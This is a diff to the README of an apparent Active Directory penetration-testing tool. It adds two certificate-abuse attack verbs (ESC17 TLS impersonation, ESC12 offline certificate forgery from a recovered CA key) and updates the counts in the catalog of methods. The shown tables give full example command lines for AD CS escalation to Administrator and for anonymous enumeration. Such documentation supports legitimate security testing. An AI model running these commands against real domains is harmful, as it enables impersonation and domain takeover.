@@ -14,7 +14,7 @@
   &nbsp;·&nbsp;
   <a href="#quick-start"><strong>QUICK START</strong></a>
   &nbsp;·&nbsp;
-  <a href="#cli-methods-76"><strong>CLI METHODS</strong></a>
+  <a href="#cli-methods-78"><strong>CLI METHODS</strong></a>
   &nbsp;·&nbsp;
   <a href="#10-starting-workflows"><strong>10 STARTING WORKFLOWS</strong></a>
   &nbsp;·&nbsp;
@@ -303,7 +303,7 @@ or stale objects can affect the result; validate the inventory with its owners.
 
 </details>
 
-## CLI methods (76)
+## CLI methods (78)
 
 The 76-method catalog is retained below. Its lab values are examples,
 not approved targets; `.local` names can resolve in real environments. Do not
@@ -352,7 +352,7 @@ default. Full help on any verb:
 | `enum ldap-users` | Anonymous LDAP user listing | `adhammer enum ldap-users --url ldap://dc.corp.local --anon` |
 | `enum anon-services` | rsync / FTP / TFTP anonymous probes | `adhammer enum anon-services --host 192.0.2.10` |
 
-### attack (36) — active, grouped by intent
+### attack (38) — active, grouped by intent
 
 <details open>
 <summary><strong>Kerberos & credentials (10)</strong> — roast, spray, TGT, DCSync, dumps, hash unmasks</summary>
@@ -396,13 +396,15 @@ default. Full help on any verb:
 </details>
 
 <details>
-<summary><strong>AD CS (3)</strong></summary>
+<summary><strong>AD CS (5)</strong></summary>
 
 | Verb | What it does | Example |
 |:--|:--|:--|
 | `attack esc1` | AD CS ESC1 chain + optional PKINIT (**auto-`--sid`**) | `adhammer attack esc1 --host dc.corp.local --domain corp.local --user Administrator --password @file:./pw --ca CORP-CA --template VulnUser --upn 'Administrator@corp.local' --pkinit --kdc dc.corp.local` |
 | `attack icpr-esc1` | Direct ICPR path (ESC1/3/6/15) with **`--sid`** support | `adhammer attack icpr-esc1 --host dc.corp.local --domain corp.local --user Administrator --password @file:./pw --ca CORP-CA --template VulnUser --target-upn 'Administrator@corp.local' --sid S-1-5-21-1-2-3-500 --out esc1.pfx` |
 | `attack esc4` | ESC4 template-DACL modify → ESC1 chain | `adhammer attack esc4 --url ldaps://dc.corp.local:636 --user Administrator --password @file:./pw --insecure --template VulnTemplate --commit` |
+| `attack esc17` | ESC17 enrollee-supplies-subject server-auth cert (dNSName SAN → TLS impersonation) | `adhammer attack esc17 --host dc.corp.local --domain corp.local --user lowpriv --password @file:./pw --ca CORP-CA --template WebServer --dns wsus.corp.local --out wsus.crt` |
+| `attack forge` | ESC12 offline cert forge from a recovered CA cert+key (→ `unpac`/`ptt`) | `adhammer attack forge --ca-cert CORP-CA.crt --ca-key CORP-CA.key.pem --upn 'Administrator@corp.local' --sid S-1-5-21-1-2-3-500 --out admin.crt` |
 
 </details>
 
